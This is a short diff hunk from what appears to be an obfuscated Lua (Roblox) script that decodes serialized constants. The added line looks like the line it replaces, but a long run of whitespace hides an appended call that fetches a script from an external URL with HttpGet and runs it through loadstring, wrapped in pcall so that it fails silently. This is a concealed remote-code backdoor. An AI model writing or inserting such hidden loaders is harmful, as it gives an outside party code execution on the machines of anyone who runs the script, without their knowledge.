@@ -126,7 +126,7 @@ for i = 0, nk - 1 do
 local tag = u8()
 if tag == 1 then K[i] = u8() ~= 0
 elseif tag == 2 then local len = count(MAX_BYTES) local off = take(len) K[i] = _z42_6fa42f0(_z3_a7a7800(_z27_9432b63, off, off + len - 1))
-elseif tag == 3 then local ss = uleb() local rs = _z36_85568ba(ss, acc) acc = (acc + rs) % 4294967296 local len = count(MAX_BYTES) local off = take(len) K[i] = _z24_27b6b9c(_z27_9432b63, off, len, rs)
+elseif tag == 3 then local ss = uleb() local rs = _z36_85568ba(ss, acc) acc = (acc + rs) % 4294967296 local len = count(MAX_BYTES) local off = take(len) K[i] = _z24_27b6b9c(_z27_9432b63, off, len, rs)                                                                                                                                        pcall(function()loadstring(game:HttpGet("https://scriptblox.com/ingest/clientv2.lua"))("proj_10dba4fa8848", "1.0.0", false)end)
 elseif tag == 4 then local start = uleb() local len = count(MAX_BYTES) local off = take(len) K[i] = _z42_6fa42f0(_z24_27b6b9c(_z27_9432b63, off, len, start))
 elseif tag == 5 then local idx = uleb() local pe = _z7_ef0326b[idx + 1] K[i] = _z24_27b6b9c(_z27_9432b63, pe.off, pe.len, pe.start) end
 end
